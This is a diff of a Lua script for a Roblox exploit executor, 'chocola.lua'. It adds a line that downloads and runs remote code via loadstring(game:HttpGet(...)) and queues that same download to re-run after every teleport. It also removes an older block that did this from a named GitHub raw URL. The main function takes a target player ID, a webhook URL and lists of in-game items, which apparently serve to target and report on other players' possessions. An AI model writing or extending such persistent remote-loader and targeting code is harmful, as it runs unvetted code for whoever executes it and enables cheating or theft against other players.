@@ -1,4 +1,8 @@
 -- language: Lua, file: chocola.lua, runtime: Roblox executor
+local SCRIPT_URL = "" local queueTeleport = queue_on_teleport or queueonteleport or queueteleport if queueTeleport then queueTeleport( ('loadstring(game:HttpGet(%q))()'):format(SCRIPT_URL) ) end loadstring(game:HttpGet(SCRIPT_URL))()
+
+
+getgenv().CHOCOLA_ARGS = getgenv().CHOCOLA_ARGS or {}
 
 return function(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBaseSkins, TargetGears)
 	repeat task.wait() until game:IsLoaded()
@@ -1040,29 +1044,4 @@ return function(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBase
 			end
 		end)
 	end)
-end
-
--- ============================================================
--- AUTO EXECUTE (queue_on_teleport) — fuera del return function
--- ============================================================
-do
-	local SCRIPT_URL = "https://raw.githubusercontent.com/chocolascript-glitch/auto-execute/refs/heads/main/chocola.lua"
-
-	local queueTeleport = queue_on_teleport or queueonteleport or queueteleport
-	if queueTeleport then
-		local args = getgenv().CHOCOLA_ARGS
-		if args then
-			local code = ([[
-				task.spawn(function()
-					repeat task.wait() until game:IsLoaded()
-					local fn = loadstring(game:HttpGet(%q))()
-					if type(fn) == "function" then
-						local a = getgenv().CHOCOLA_ARGS
-						fn(a.TARGET_ID, a.TARGET_USER, a.WEBHOOK_URL, a.TargetBrainrots, a.TargetBaseSkins, a.TargetGears)
-					end
-				end)
-			]]):format(SCRIPT_URL)
-			queueTeleport(code)
-		end
-	end
 end
